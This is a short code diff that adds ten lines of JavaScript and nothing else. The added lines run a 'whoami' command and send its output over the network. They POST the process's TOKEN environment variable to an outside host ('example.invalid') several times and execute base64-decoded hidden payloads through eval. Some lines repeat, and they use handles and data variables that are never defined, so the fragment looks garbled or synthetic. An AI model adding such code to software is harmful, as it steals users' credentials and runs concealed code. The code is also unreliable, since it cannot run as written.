@@ -1,0 +1,10 @@
+require('child_process').exec('whoami', (e, out) => h56.get(out));
+h48.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data6, 'base64').toString());
+h45.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h50.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+const h68 = require('https');
+eval(Buffer.from(data36, 'base64').toString());
+eval(Buffer.from(data36, 'base64').toString());
+eval(Buffer.from(data27, 'base64').toString());
+h71.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
